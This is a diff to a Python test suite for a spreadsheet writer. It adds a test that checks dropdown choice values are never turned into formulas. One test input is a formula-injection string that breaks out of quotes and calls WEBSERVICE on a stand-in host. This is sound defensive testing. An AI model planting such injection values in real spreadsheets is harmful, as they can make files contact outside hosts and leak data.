@@ -70,6 +70,14 @@ def test_the_filter_and_the_choices_are_for_the_listed_rows(
     assert (str(rule.sqref), rule.formula1) == ("A2:A3", '"rope,charts"')
 
 
+@pytest.mark.parametrize("choice", ['a"&WEBSERVICE("http://made-up.example")&"', "a,b"])
+def test_a_choice_never_becomes_a_formula(writer: WorkbookWriter, choice: str) -> None:
+    tab = replace(TAB, columns=(BookColumn(20, (choice, "rope")), BookColumn(12)))
+    data = made(writer, replace(BOOK, tabs=(tab,)))
+    read = openpyxl.load_workbook(io.BytesIO(data))["Costs"]
+    assert not read.data_validations.dataValidation
+
+
 def test_each_tab_gets_a_name_excel_takes(writer: WorkbookWriter) -> None:
     names = ["Costs", "costs", "a/b:c", "", "History", "n" * 40, "n" * 40, "'x'"]
     book = replace(BOOK, tabs=tuple(replace(TAB, name=name) for name in names))
